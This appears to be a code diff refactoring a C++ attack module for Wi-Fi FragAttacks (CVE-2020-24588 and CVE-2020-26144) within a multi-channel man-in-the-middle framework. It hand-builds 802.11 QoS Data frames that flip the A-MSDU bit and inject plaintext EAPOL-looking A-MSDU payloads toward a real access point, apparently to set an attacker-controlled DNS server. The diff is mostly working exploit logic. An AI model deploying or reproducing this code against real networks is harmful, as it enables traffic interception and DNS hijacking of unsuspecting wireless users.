@@ -1,4 +1,5 @@
 #include "attacks/mc_mitm/amsdu/amsdu.h"
+#include "net_parser/dot11/dot11_defs.h"
 #include <arpa/inet.h>
 #include <cerrno>
 #include <cstring>
@@ -74,7 +75,7 @@ void AmsduAttack::flip_amsdu_bit(frame_raw_t &raw) {
     if(raw.size() <= qos_off) return;
     raw[qos_off] |= 0x80;  // A-MSDU Present = bit 7 of QoS Control byte 0
 }
-void AmsduAttack::handle_rx_real_chan(const unique_ptr<PDU> &pdu, const frame_raw_t &raw) {
+void AmsduAttack::handle_rx_real_chan(const frame_raw_t &raw) {
     process_pending_hooks();
     if(is_trigger_frame(raw)) {
         log(LogLevel::INFO, "A-MSDU CVE-2020-24588: trigger frame (inner={}B), flipping A-MSDU bit", watch_inner_size);
@@ -84,11 +85,11 @@ void AmsduAttack::handle_rx_real_chan(const unique_ptr<PDU> &pdu, const frame_ra
         cve24588_flipped_ = true;
         return;
     }
-    McMitm::handle_rx_real_chan(pdu, raw);
+    McMitm::handle_rx_real_chan(raw);
 }
-void AmsduAttack::handle_rx_rogue_chan(const unique_ptr<PDU> &pdu, const frame_raw_t &raw) {
+void AmsduAttack::handle_rx_rogue_chan(const frame_raw_t &raw) {
     process_pending_hooks();
-    McMitm::handle_rx_rogue_chan(pdu, raw);
+    McMitm::handle_rx_rogue_chan(raw);
 }
 // CVE-2020-26144 - plaintext EAPOL-looking A-MSDU injection
 // A-MSDU subframe:  dst(6) + src(6) + len(2) + data + padding
@@ -192,16 +193,21 @@ void AmsduAttack::inject_amsdu_26144() {
     cve26144_injected_ = true;
     log(LogLevel::INFO, "A-MSDU CVE-2020-26144: injecting plaintext EAPOL A-MSDU -> real AP (dns={})", attacker_dns_v6);
     const MacAddr ap_mac = ap.get(SK::mac);
-    const auto client_mac = client_state.get_mac();
-    // Dot11QoSData: client -> AP (toDS=1, fromDS=0)
-    Dot11QoSData frame(tins_mac(ap_mac), tins_mac(client_mac));
-    frame.addr3(tins_mac(ap_mac));
-    frame.to_ds(1);
-    frame.from_ds(0);
-    // A-MSDU Present = bit 7 of QoS Control byte 0 (little-endian: 0x0080)
-    frame.qos_control(0x0080);
-    frame.inner_pdu(RawPDU(build_amsdu_payload()));
-    send_to_real(frame);
+    const MacAddr client_mac = client_state.get_mac();
+    // QoS Data frame: client -> AP (toDS=1, fromDS=0)
+    dot11::MgmtHdr hdr{};
+    hdr.fc = {dot11::make_fc0(dot11::TYPE_DATA, dot11::QOS_DATA), dot11::FC1_TO_DS};
+    hdr.addr1 = ap_mac;
+    hdr.addr2 = client_mac;
+    hdr.addr3 = ap_mac;
+    frame_raw_t frame(sizeof(hdr) + 2); // +2 for QoS Control
+    memcpy(frame.data(), &hdr, sizeof(hdr));
+    // A-MSDU Present = bit 7 of QoS Control byte 0 (LE: 0x0080)
+    frame[sizeof(hdr)] = 0x80;
+    frame[sizeof(hdr) + 1] = 0x00;
+    const auto payload = build_amsdu_payload();
+    frame.insert(frame.end(), payload.begin(), payload.end());
+    send_to_real(ensure_radiotap(frame));
 }
 // CVE-2020-24588 - trigger packet sender (C++ raw socket)
 uint16_t AmsduAttack::ip_checksum(const uint8_t *buf, const size_t len) {
